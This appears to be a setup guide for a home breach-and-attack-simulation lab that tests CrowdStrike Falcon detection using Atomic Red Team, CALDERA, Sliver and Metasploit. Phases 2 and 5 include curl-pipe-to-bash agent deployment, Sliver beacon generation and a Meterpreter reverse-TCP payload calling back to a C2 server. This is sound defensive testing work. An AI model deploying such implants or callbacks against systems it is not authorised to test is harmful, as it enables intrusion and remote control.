@@ -1,0 +1,663 @@
+Scheduled
+Set up recurring tasks for this project.
+
+Setup Instructions
+# Group A — BAS Lab Provisioning Guide
+ 
+> **Your setup:** Apple Silicon Mac, 32 GB RAM, UTM, existing Windows VM with Atomic Red Team + CrowdStrike.
+> **Goal:** Add 2 Linux endpoints + 2 infrastructure VMs, staying under ~10 GB total VM RAM.
+ 
+---
+ 
+## What you're building
+ 
+| VM | OS | RAM | Role | CrowdStrike? |
+|----|-----|-----|------|-------------|
+| WIN-WKS-01 | Windows 11 | 4 GB | **Already exists** — Atomic Red Team | Yes |
+| LNX-UBU-01 | Ubuntu 22.04 Server ARM64 | 2 GB | Atomic RT + CALDERA agent | Yes |
+| LNX-DEB-01 | Debian 12 Server ARM64 | 1 GB | Atomic RT (lightweight) | Yes |
+| CALDERA-SVR | Ubuntu 22.04 Server ARM64 | 1 GB | CALDERA server (Docker) | **No** |
+| C2-SVR | Ubuntu 22.04 Server ARM64 | 1 GB | Sliver + Metasploit listeners | **No** |
+ 
+**Peak RAM when all running:** ~9 GB (leaves 23 GB for macOS + your work)
+ 
+---
+ 
+## Phase 1 — Download everything first
+ 
+Before creating any VMs, grab these files on your Mac:
+ 
+### 1.1 Ubuntu 22.04 Server ARM64 ISO
+ 
+Go to: **https://cdimage.ubuntu.com/releases/22.04/release/**
+ 
+Download: `ubuntu-22.04.5-live-server-arm64.iso` (~1.8 GB)
+ 
+> Why 22.04 instead of 24.04? Better CrowdStrike ARM64 sensor compatibility — 22.04 LTS has the longest track record with Falcon on aarch64. You can upgrade later.
+ 
+### 1.2 Debian 12 ARM64 netinst ISO
+ 
+Go to: **https://www.debian.org/distrib/netinst**
+ 
+Download the **arm64** netinst ISO (~400 MB). Look for: `debian-12.x.x-arm64-netinst.iso`
+ 
+### 1.3 CrowdStrike Falcon sensor for Linux (ARM64 / aarch64)
+ 
+1. Log into your Falcon console: **https://falcon.crowdstrike.com**
+2. Go to **Host setup and management → Sensor Downloads**
+3. Under Linux, find the **Ubuntu/Debian** `.deb` package
+4. **Critical:** Make sure you download the **aarch64 / ARM64** version, not x86_64
+5. Also copy your **Customer ID (CID)** from this page — you'll need it during install
+6. If your tenant uses installation tokens, copy that too
+ 
+### 1.4 Note your network setup
+ 
+In UTM, you'll want all VMs on the same virtual network so the CALDERA server can reach the agents. Use UTM's **Shared Network** mode (default) — this gives each VM a NAT'd IP that can talk to the others via the host.
+ 
+To find each VM's IP after boot: `ip addr show` (look for the `enp0s*` or `eth0` interface).
+ 
+---
+ 
+## Phase 2 — Create LNX-UBU-01 (Ubuntu 22.04 Server)
+ 
+This is your primary Linux BAS endpoint. It gets the CrowdStrike sensor, Atomic Red Team, and the CALDERA agent.
+ 
+### 2.1 Create the VM in UTM
+ 
+1. Open UTM → click **+** → **Virtualize** → **Linux**
+2. Browse to your Ubuntu 22.04 ARM64 ISO
+3. Configure hardware:
+   - **RAM:** 2048 MB (2 GB)
+   - **CPU Cores:** 2
+4. Storage: **25 GB** (plenty for server + tools)
+5. Skip shared directory for now
+6. Name it: `LNX-UBU-01`
+7. Save and boot
+ 
+### 2.2 Install Ubuntu Server
+ 
+Walk through the standard Ubuntu Server installer:
+ 
+- Language: English
+- Keyboard: your layout
+- Network: use DHCP (default)
+- Storage: **Use entire disk** (it's a virtual disk, no risk)
+- Your name: `baslab`
+- Server name: `lnx-ubu-01` ← **important for Falcon host identification**
+- Username: `baslab`
+- Password: pick something you'll remember
+- **Install OpenSSH server: YES** ← check this box
+- No extra snaps needed
+ 
+Wait for install to complete, then reboot. Eject the ISO in UTM when prompted.
+ 
+### 2.3 Post-install basics
+ 
+After first boot and login:
+ 
+```bash
+# Update everything
+sudo apt update && sudo apt upgrade -y
+ 
+# Install essentials
+sudo apt install -y curl wget git unzip apt-transport-https ca-certificates software-properties-common
+```
+ 
+### 2.4 Install CrowdStrike Falcon sensor
+ 
+Transfer the `.deb` file you downloaded to the VM. Easiest methods:
+ 
+**Option A — SCP from your Mac** (if SSH is running on the VM):
+```bash
+# On your Mac, find the VM's IP first (run `ip addr show` inside the VM)
+scp ~/Downloads/falcon-sensor_*.deb baslab@<VM_IP>:~/
+```
+ 
+**Option B — Shared directory** in UTM settings, or use `python3 -m http.server` on your Mac and `wget` from the VM.
+ 
+Once the file is on the VM:
+ 
+```bash
+# Install the sensor
+sudo dpkg -i falcon-sensor_*.deb
+ 
+# Set your Customer ID (replace with your actual CID)
+sudo /opt/CrowdStrike/falconctl -s --cid=YOUR_CID_HERE
+ 
+# If your tenant requires an installation token:
+# sudo /opt/CrowdStrike/falconctl -s --provisioning-token=YOUR_TOKEN_HERE
+ 
+# Start the sensor
+sudo systemctl start falcon-sensor
+sudo systemctl enable falcon-sensor
+ 
+# Verify it's running
+ps -e | grep falcon-sensor
+# You should see a falcon-sensor process
+ 
+# Double-check
+sudo /opt/CrowdStrike/falconctl -g --cid
+```
+ 
+Go to your Falcon console → **Host setup and management → Newly Installed Sensors** to confirm `lnx-ubu-01` shows up. It may take 2-5 minutes.
+ 
+### 2.5 Install PowerShell Core (required for Atomic Red Team)
+ 
+```bash
+# Install PowerShell on Ubuntu 22.04 ARM64
+sudo apt-get install -y wget apt-transport-https
+wget -q "https://packages.microsoft.com/config/ubuntu/22.04/packages-microsoft-prod.deb"
+sudo dpkg -i packages-microsoft-prod.deb
+rm packages-microsoft-prod.deb
+sudo apt-get update
+sudo apt-get install -y powershell
+```
+ 
+Verify: `pwsh --version` should output something like `PowerShell 7.x.x`
+ 
+### 2.6 Install Atomic Red Team
+ 
+```bash
+# Launch PowerShell
+pwsh
+ 
+# Inside pwsh:
+IEX (IWR 'https://raw.githubusercontent.com/redcanaryco/invoke-atomicredteam/master/install-atomicredteam.ps1' -UseBasicParsing)
+Install-AtomicRedTeam -getAtomics -Force
+```
+ 
+Test it works:
+ 
+```powershell
+# Still in pwsh:
+Import-Module "~/AtomicRedTeam/invoke-atomicredteam/Invoke-AtomicRedTeam.psd1" -Force
+ 
+# Dry run a simple test (T1087.001 — Account Discovery: Local Account)
+Invoke-AtomicTest T1087.001 -ShowDetailsBrief
+```
+ 
+### 2.7 Set up Atomic Runner (automated scheduling)
+ 
+```powershell
+# Still in pwsh:
+Import-Module "~/AtomicRedTeam/invoke-atomicredteam/Invoke-AtomicRedTeam.psd1" -Force
+ 
+# Install the runner — this creates a cron job on Linux
+Install-AtomicRunner
+ 
+# This creates ~/AtomicRunner/AtomicRunnerSchedule.csv
+# By default ALL tests are DISABLED
+```
+ 
+Now edit the schedule to enable specific tests. Exit pwsh first, then:
+ 
+```bash
+# Open the schedule CSV
+nano ~/AtomicRunner/AtomicRunnerSchedule.csv
+```
+ 
+Find these technique rows and change `Enabled` from `FALSE` to `TRUE`:
+ 
+| Technique | Name | Why |
+|-----------|------|-----|
+| T1087.001 | Account Discovery: Local Account | Recon — should trigger Falcon IOA |
+| T1053.003 | Cron (Scheduled Task) | Persistence — classic Linux attack |
+| T1059.004 | Unix Shell | Execution — bash-based attacks |
+| T1070.004 | File Deletion | Defense evasion |
+| T1105 | Ingress Tool Transfer | Falcon should flag curl/wget of "tools" |
+| T1222.002 | Linux File and Directory Permissions Mod | Privilege escalation indicator |
+| T1548.001 | Setuid and Setgid | Privilege escalation |
+ 
+Save the file. The Atomic Runner cron job will cycle through these on a schedule automatically.
+ 
+### 2.8 Install CALDERA Sandcat agent
+ 
+This step connects your Linux endpoint to the CALDERA server. **Do this AFTER Phase 4 (CALDERA server setup).**
+ 
+```bash
+# Replace CALDERA_SERVER_IP with the IP of your CALDERA-SVR VM
+# The server listens on port 8888 by default
+server="http://CALDERA_SERVER_IP:8888"
+ 
+# Download and run the Sandcat agent
+curl -s -X POST $server/api/v2/deploy/commands \
+  -H "Content-Type: application/json" \
+  -d '{"platform":"linux","agent":"sandcat"}' | bash
+```
+ 
+Or just copy the one-liner from the CALDERA web UI (Plugins → Access → Deploy an agent → Linux).
+ 
+---
+ 
+## Phase 3 — Create LNX-DEB-01 (Debian 12 Minimal)
+ 
+This is your lightweight second Linux endpoint. Only 1 GB RAM.
+ 
+### 3.1 Create the VM in UTM
+ 
+1. UTM → **+** → **Virtualize** → **Linux**
+2. Browse to the Debian 12 ARM64 netinst ISO
+3. Configure:
+   - **RAM:** 1024 MB (1 GB)
+   - **CPU Cores:** 1
+4. Storage: **15 GB**
+5. Name: `LNX-DEB-01`
+6. Save and boot
+ 
+### 3.2 Install Debian
+ 
+Walk through the Debian installer:
+ 
+- Language/locale: English
+- Hostname: `lnx-deb-01` ← **important for Falcon**
+- Domain: leave blank
+- Root password: set one (or skip and use sudo)
+- User: `baslab`
+- Partitioning: **Guided — use entire disk**
+- Software selection: **Uncheck everything** except:
+  - [x] SSH server
+  - [x] Standard system utilities
+  - Do NOT install a desktop environment — this keeps it under 1 GB RAM
+ 
+### 3.3 Post-install + CrowdStrike + Atomic RT
+ 
+After reboot and login, the process is nearly identical to Ubuntu:
+ 
+```bash
+# Update
+sudo apt update && sudo apt upgrade -y
+ 
+# Install essentials
+sudo apt install -y curl wget git unzip ca-certificates gnupg
+ 
+# Install CrowdStrike (same .deb works for Debian)
+# Transfer the file via SCP first:
+# (from your Mac): scp ~/Downloads/falcon-sensor_*.deb baslab@<VM_IP>:~/
+sudo dpkg -i falcon-sensor_*.deb
+sudo /opt/CrowdStrike/falconctl -s --cid=YOUR_CID_HERE
+sudo systemctl start falcon-sensor
+sudo systemctl enable falcon-sensor
+ 
+# Verify
+ps -e | grep falcon-sensor
+```
+ 
+Install PowerShell (Debian 12):
+ 
+```bash
+# For Debian 12 on ARM64, install via .tar.gz method:
+wget "https://github.com/PowerShell/PowerShell/releases/download/v7.4.7/powershell-7.4.7-linux-arm64.tar.gz"
+sudo mkdir -p /opt/microsoft/powershell/7
+sudo tar zxf powershell-7.4.7-linux-arm64.tar.gz -C /opt/microsoft/powershell/7
+sudo chmod +x /opt/microsoft/powershell/7/pwsh
+sudo ln -s /opt/microsoft/powershell/7/pwsh /usr/local/bin/pwsh
+ 
+# Verify
+pwsh --version
+```
+ 
+> **Note:** Check https://github.com/PowerShell/PowerShell/releases for the latest ARM64 tar.gz if 7.4.7 is outdated when you do this.
+ 
+Then install Atomic Red Team and set up the Runner exactly as in Steps 2.6 and 2.7 above.
+ 
+---
+ 
+## Phase 4 — Create CALDERA-SVR (Infrastructure)
+ 
+This VM runs the CALDERA server. **No CrowdStrike sensor** on this one.
+ 
+### 4.1 Create the VM
+ 
+1. UTM → **+** → **Virtualize** → **Linux**
+2. Use the same Ubuntu 22.04 ARM64 ISO
+3. Configure:
+   - **RAM:** 1024 MB (1 GB)
+   - **CPU Cores:** 1
+4. Storage: **20 GB**
+5. Name: `CALDERA-SVR`
+6. Install Ubuntu Server (hostname: `caldera-svr`, user: `baslab`)
+ 
+### 4.2 Install Docker
+ 
+```bash
+sudo apt update && sudo apt upgrade -y
+ 
+# Install Docker
+sudo apt install -y docker.io docker-compose
+sudo systemctl enable docker
+sudo systemctl start docker
+sudo usermod -aG docker $USER
+ 
+# Log out and back in for group change to take effect
+exit
+```
+ 
+### 4.3 Install CALDERA
+ 
+```bash
+# Clone CALDERA with all plugins
+git clone https://github.com/mitre/caldera.git --recursive
+cd caldera
+ 
+# Build the full variant (includes atomic + emu plugins)
+docker build --build-arg VARIANT=full -t caldera .
+ 
+# Run it
+docker run -d --restart unless-stopped \
+  --name caldera \
+  -p 8888:8888 \
+  -p 7010:7010 \
+  -p 7011:7011 \
+  -p 7012:7012 \
+  caldera
+ 
+# Ports:
+#   8888 = Web UI + REST API
+#   7010 = HTTP contact (agent comms)
+#   7011 = UDP contact
+#   7012 = TCP contact
+```
+ 
+Wait ~60 seconds for CALDERA to start, then verify:
+ 
+```bash
+curl http://localhost:8888
+# Should return HTML
+```
+ 
+### 4.4 Access the CALDERA UI
+ 
+From any VM or your Mac's browser, go to: `http://<CALDERA_SVR_IP>:8888`
+ 
+Default credentials:
+- **Red team:** `red` / `admin`
+- **Blue team:** `blue` / `admin`
+- **Admin:** `admin` / `admin`
+ 
+> **Change these passwords immediately** in `conf/default.yml` before exposing to any network.
+ 
+### 4.5 Create a Linux adversary profile
+ 
+In the CALDERA UI:
+ 
+1. Go to **Campaigns → Adversaries**
+2. Click **+ New Profile**, name it `Linux-BAS-Weekly`
+3. Add these abilities (search by technique ID):
+   - **T1087.001** — Account Discovery: Local Account
+   - **T1082** — System Information Discovery
+   - **T1053.003** — Cron persistence
+   - **T1105** — Ingress Tool Transfer
+   - **T1070.004** — Indicator Removal: File Deletion
+   - **T1059.004** — Unix Shell execution
+4. Click **Save Profile**
+ 
+You can also import the pre-built profiles from the `emu` plugin for more complete adversary emulations (e.g., APT3, APT29, Sandworm).
+ 
+### 4.6 Schedule a recurring CALDERA operation
+ 
+Create a script on the CALDERA server that kicks off an operation via the REST API:
+ 
+```bash
+cat > ~/run-caldera-operation.sh << 'EOF'
+#!/bin/bash
+CALDERA="http://localhost:8888"
+API_KEY="ADMIN_API_KEY_HERE"
+ 
+# Start an operation using the Linux-BAS-Weekly profile
+curl -s -X POST "$CALDERA/api/v2/operations" \
+  -H "KEY: $API_KEY" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "name": "BAS-Auto-'"$(date +%Y%m%d-%H%M)"'",
+    "adversary": {"adversary_id": "YOUR_ADVERSARY_ID"},
+    "planner": {"id": "atomic"},
+    "source": {"id": "basic"},
+    "auto_close": true,
+    "jitter": "4/8",
+    "group": "red"
+  }'
+echo ""
+echo "[$(date)] Operation started"
+EOF
+ 
+chmod +x ~/run-caldera-operation.sh
+```
+ 
+> **To find your adversary_id and API key:**
+> - API key: check `conf/default.yml` or the CALDERA admin settings
+> - Adversary ID: `curl -s http://localhost:8888/api/v2/adversaries -H "KEY: YOUR_API_KEY" | python3 -m json.tool`
+ 
+Add a cron job to run it automatically:
+ 
+```bash
+# Run a CALDERA operation every day at 2 AM
+(crontab -l 2>/dev/null; echo "0 2 * * * /home/baslab/run-caldera-operation.sh >> /home/baslab/caldera-ops.log 2>&1") | crontab -
+```
+ 
+---
+ 
+## Phase 5 — Create C2-SVR (Sliver + Metasploit)
+ 
+Your attacker infrastructure VM. **No CrowdStrike sensor.**
+ 
+### 5.1 Create the VM
+ 
+Same as Phase 4: Ubuntu 22.04 ARM64, 1 GB RAM, 1 vCPU, 20 GB disk, hostname `c2-svr`.
+ 
+### 5.2 Install Sliver
+ 
+```bash
+sudo apt update && sudo apt upgrade -y
+ 
+# Install Sliver C2 framework
+curl https://sliver.sh/install | sudo bash
+ 
+# Start Sliver (interactive console)
+sliver
+```
+ 
+### 5.3 Generate implants for your endpoints
+ 
+Inside the Sliver console:
+ 
+```
+# Generate a Linux beacon (for LNX-UBU-01 and LNX-DEB-01)
+generate beacon --os linux --arch arm64 --mtls <C2_SVR_IP> --save /home/baslab/implants/
+ 
+# Generate a Windows beacon (for your existing WIN-WKS-01)
+# Note: Windows on ARM needs the arm64 arch too if your Win VM is ARM
+generate beacon --os windows --arch arm64 --mtls <C2_SVR_IP> --save /home/baslab/implants/
+ 
+# Start the mTLS listener
+mtls --lport 8443
+```
+ 
+Transfer the implants to the target VMs and execute them to test if CrowdStrike detects the C2 callback. **This is the whole point** — you want Falcon to catch these.
+ 
+### 5.4 Install Metasploit (optional, for known-signature testing)
+ 
+```bash
+# Install Metasploit Framework
+curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall
+chmod +x msfinstall
+./msfinstall
+ 
+# Launch
+msfconsole
+```
+ 
+Generate simple payloads to test Falcon's signature-based detection:
+ 
+```
+# Inside msfconsole:
+use payload/linux/aarch64/meterpreter_reverse_tcp
+set LHOST <C2_SVR_IP>
+set LPORT 4444
+generate -f elf -o /home/baslab/implants/linux_meterpreter
+```
+ 
+---
+ 
+## Phase 6 — macOS host rotation script
+ 
+This script automates the Group A boot/run/shutdown cycle. Save it on your Mac.
+ 
+### 6.1 Create the rotation script
+ 
+```bash
+cat > ~/bas-lab/group-a-rotate.sh << 'SCRIPT'
+#!/bin/bash
+# Group A rotation script for BAS lab
+# Runs infrastructure VMs (always on) + Group A endpoints
+# Designed to run overnight via launchd
+ 
+LOG=~/bas-lab/logs/group-a-$(date +%Y%m%d).log
+mkdir -p ~/bas-lab/logs
+ 
+echo "=== Group A started at $(date) ===" >> "$LOG"
+ 
+# Ensure infrastructure VMs are running
+echo "[$(date)] Starting infrastructure VMs..." >> "$LOG"
+utmctl start "CALDERA-SVR" 2>/dev/null
+utmctl start "C2-SVR" 2>/dev/null
+sleep 60  # Wait for services to come up
+ 
+# Start Group A endpoints
+echo "[$(date)] Starting Group A endpoints..." >> "$LOG"
+utmctl start "LNX-UBU-01" 2>/dev/null
+utmctl start "LNX-DEB-01" 2>/dev/null
+# WIN-WKS-01 omitted if you want to start it manually, or uncomment:
+# utmctl start "WIN-WKS-01" 2>/dev/null
+ 
+# Wait for Atomic Runner to cycle + CALDERA operation to complete
+# 5 hours = 18000 seconds (adjust based on how many atomics you enabled)
+echo "[$(date)] Waiting 5 hours for attack simulations..." >> "$LOG"
+sleep 18000
+ 
+# Shut down Group A endpoints (infra stays running)
+echo "[$(date)] Shutting down Group A endpoints..." >> "$LOG"
+utmctl stop "LNX-UBU-01" 2>/dev/null
+utmctl stop "LNX-DEB-01" 2>/dev/null
+# utmctl stop "WIN-WKS-01" 2>/dev/null
+ 
+echo "=== Group A finished at $(date) ===" >> "$LOG"
+SCRIPT
+ 
+chmod +x ~/bas-lab/group-a-rotate.sh
+```
+ 
+### 6.2 Schedule with launchd (runs daily at midnight)
+ 
+```bash
+mkdir -p ~/Library/LaunchAgents
+ 
+cat > ~/Library/LaunchAgents/com.baslab.groupa.plist << 'PLIST'
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN"
+  "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>Label</key>
+    <string>com.baslab.groupa</string>
+    <key>ProgramArguments</key>
+    <array>
+        <string>/bin/bash</string>
+        <string>-c</string>
+        <string>$HOME/bas-lab/group-a-rotate.sh</string>
+    </array>
+    <key>StartCalendarInterval</key>
+    <dict>
+        <key>Hour</key>
+        <integer>0</integer>
+        <key>Minute</key>
+        <integer>0</integer>
+    </dict>
+    <key>StandardOutPath</key>
+    <string>/tmp/baslab-groupa-stdout.log</string>
+    <key>StandardErrorPath</key>
+    <string>/tmp/baslab-groupa-stderr.log</string>
+</dict>
+</plist>
+PLIST
+ 
+# Load the schedule
+launchctl load ~/Library/LaunchAgents/com.baslab.groupa.plist
+```
+ 
+> **Note:** `utmctl` must be in your PATH. If UTM was installed from the App Store, you may need to reference it by full path or create an alias. Test with `utmctl list` first.
+ 
+---
+ 
+## Phase 7 — Verify everything in Falcon
+ 
+After the first rotation completes, check your Falcon console:
+ 
+### What to look for
+ 
+1. **Host Management → Hosts**
+   - You should see 3 hosts: `win-wks-01`, `lnx-ubu-01`, `lnx-deb-01`
+   - Confirm each shows the correct OS and "Sensor Running" status
+ 
+2. **Activity → Detections**
+   - Atomic Red Team tests should generate IOAs (Indicators of Attack)
+   - CALDERA operations generate multi-step attack chains
+   - Look for detections mapped to MITRE techniques
+ 
+3. **Investigate → Host Timeline**
+   - Pick any host and review the process tree
+   - You should see `pwsh` spawning the atomic tests
+ 
+4. **Dashboards**
+   - Create a custom dashboard filtered by host group
+   - Add widgets for: detection count by technique, detections by host, detection severity distribution
+ 
+### Tagging your hosts for dashboard filtering
+ 
+In Falcon → **Host setup and management → Groups**:
+1. Create a group called `BAS-Lab-Linux`
+2. Create a group called `BAS-Lab-Windows`
+3. Assign your hosts accordingly
+ 
+This lets you build dashboard views comparing Windows vs. Linux detection rates.
+ 
+---
+ 
+## Quick reference — IPs and credentials
+ 
+Fill this in as you build each VM:
+ 
+| VM | IP Address | SSH User | Notes |
+|----|-----------|----------|-------|
+| WIN-WKS-01 | ___.___.___.___  | N/A (RDP) | Existing |
+| LNX-UBU-01 | ___.___.___.___  | baslab | Falcon + Atomic + CALDERA |
+| LNX-DEB-01 | ___.___.___.___  | baslab | Falcon + Atomic RT |
+| CALDERA-SVR | ___.___.___.___  | baslab | Web UI :8888 |
+| C2-SVR | ___.___.___.___  | baslab | Sliver :8443, MSF :4444 |
+ 
+---
+ 
+## Troubleshooting
+ 
+**Falcon sensor won't start on ARM64:**
+- Confirm you downloaded the aarch64 `.deb`, not x86_64
+- Check: `dpkg --print-architecture` should say `arm64`
+- Check logs: `sudo journalctl -u falcon-sensor -n 50`
+ 
+**CALDERA agent won't connect:**
+- Verify network connectivity: `curl http://CALDERA_IP:8888` from the endpoint
+- Check that UTM networking mode is **Shared Network** on all VMs
+- The Sandcat agent needs outbound access to port 8888
+ 
+**Sliver beacon blocked immediately:**
+- This is a *good sign* — CrowdStrike is doing its job
+- Check Falcon detections for the C2 callback alert
+- Try different transport protocols (HTTP, DNS) to test coverage
+ 
+**PowerShell won't install on Debian ARM64:**
+- The Microsoft APT repo may not have ARM64 packages for Debian
+- Use the tar.gz method shown in Phase 3 instead
+- Verify the download URL matches your pwsh version at GitHub releases
+ 
+**VM runs out of disk:**
+- Atomic Red Team downloads ~1.5 GB of test payloads
+- Make sure you allocated at least 15 GB for endpoints, 20 GB for infra
